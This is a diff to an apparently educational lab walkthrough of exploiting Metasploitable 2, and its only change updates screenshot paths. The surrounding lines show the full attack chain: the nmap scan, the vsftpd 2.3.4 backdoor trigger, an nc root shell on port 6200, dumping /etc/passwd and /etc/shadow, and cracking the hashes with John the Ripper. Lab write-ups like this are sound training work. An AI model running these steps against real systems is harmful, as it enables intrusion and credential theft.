@@ -23,7 +23,7 @@ A full attack chain against Metasploitable 2, from reconnaissance to root access
 ```bash
 nmap -sV 192.168.190.4
 ```
-![nmap scan](01-nmap.png)
+![nmap scan](Metasploitable%20lab%20walkthrough%20screenshots/01-nmap.png)
 
 The scan revealed **vsftpd 2.3.4** on port 21 — a version known to ship with a backdoor (CVE-2011-2523).
 
@@ -37,7 +37,7 @@ USER hacker:)
 PASS go
 ```
 
-![backdoor trigger](02-backdoor.png)
+![backdoor trigger](Metasploitable%20lab%20walkthrough%20screenshots/02-backdoor.png)
 
 Then connect to the backdoor shell on port 6200:
 
@@ -46,7 +46,7 @@ nc 192.168.190.4 6200
 id
 ```
 
-![root shell](03-root-shell.png)
+![root shell](Metasploitable%20lab%20walkthrough%20screenshots/03-root-shell.png)
 
 **Result:** `uid=0(root)` — full root access.
 
@@ -58,13 +58,13 @@ With root access, I dumped the account and password-hash files:
 cat /etc/passwd
 ```
 
-![etc passwd](04-passwd.png)
+![etc passwd](Metasploitable%20lab%20walkthrough%20screenshots/04-passwd.png)
 
 ```bash
 cat /etc/shadow
 ```
 
-![etc shadow](05-shadow.png)
+![etc shadow](Metasploitable%20lab%20walkthrough%20screenshots/05-shadow.png)
 
 Reading `/etc/shadow` is only possible because the backdoor gave me root.
 
@@ -79,7 +79,7 @@ john --single hashes.txt
 john --show hashes.txt
 ```
 
-![cracked passwords](06-cracked.png)
+![cracked passwords](Metasploitable%20lab%20walkthrough%20screenshots/06-cracked.png)
 
 ### Results — 6 of 7 cracked
 
